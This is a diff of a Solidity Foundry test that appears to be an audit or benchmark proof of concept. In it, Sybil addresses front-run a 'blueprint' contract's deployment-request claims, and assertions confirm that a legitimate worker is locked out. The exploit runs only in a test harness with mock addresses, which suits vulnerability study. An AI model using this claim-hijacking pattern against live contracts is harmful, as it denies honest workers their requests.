@@ -1,65 +1,42 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L02_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xBEEF);
-    address constant ATTACKER = address(0xBAD);
-
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 1 ether);
-
-        mockToken.mint(VICTIM, 10 ether);
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createPaidRequest(address user, bytes32 pid) private returns (bytes32) {
-        vm.prank(user);
-        return blueprint.createAgentWithToken(
-            pid, "proposal", address(0), "server", address(mockToken)
-        );
-    }
-
-    function _submitData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        _setupPayment();
+        address victim = address(0xBEEF);
+        address legitWorker = address(0xCAFE);
 
-        bytes32 pid1 = keccak256("project-1");
-        bytes32 pid2 = keccak256("project-2");
+        // Baseline: a fresh deployment request can be claimed by a legitimate worker.
+        bytes32 pid1 = bytes32(uint256(1));
+        vm.prank(victim);
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(pid1, "proposal1", "server1");
 
-        // Baseline: honest worker can claim an unassigned paid request.
-        bytes32 req1 = _createPaidRequest(VICTIM, pid1);
-        vm.prank(workerAddress);
-        bool okBefore = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            _submitData(pid1, req1)
-        );
-        assertTrue(okBefore, "baseline claim failed");
+        bytes memory claim1 = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1);
+        vm.prank(legitWorker);
+        bool okBefore = _probe("legitWorkerClaimsFreshRequest", address(blueprint), claim1);
+        assertTrue(okBefore, "baseline legitimate claim failed");
 
-        // Victim creates another paid request.
-        bytes32 req2 = _createPaidRequest(VICTIM, pid2);
-
-        // Attacker backruns and claims the request before any honest worker.
-        vm.prank(ATTACKER);
+        // Attack: a Sybil swarm of distinct worker EOAs claims fresh requests.
+        bytes32 pid2 = bytes32(uint256(2));
+        vm.prank(victim);
+        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequest(pid2, "proposal2", "server2");
+        vm.prank(address(0xA11CE));
         blueprint.submitDeploymentRequest(pid2, req2);
 
-        // Honest worker can no longer claim the same request.
-        vm.prank(workerAddress);
-        bool okAfter = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            _submitData(pid2, req2)
-        );
-        assertFalse(okAfter, "operation still works");
+        bytes32 pid3 = bytes32(uint256(3));
+        vm.prank(victim);
+        bytes32 req3 = blueprint.createProjectIDAndDeploymentRequest(pid3, "proposal3", "server3");
+        vm.prank(address(0xB0B));
+        blueprint.submitDeploymentRequest(pid3, req3);
+
+        // Post-attack: the legitimate worker cannot claim the fresh request now bound to an attacker worker.
+        bytes memory claim2 = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2);
+        vm.prank(legitWorker);
+        bool okAfter = _probe("legitWorkerClaimsFreshRequest", address(blueprint), claim2);
+        assertFalse(okAfter, "legitimate worker still able to claim after attacker");
     }
 }
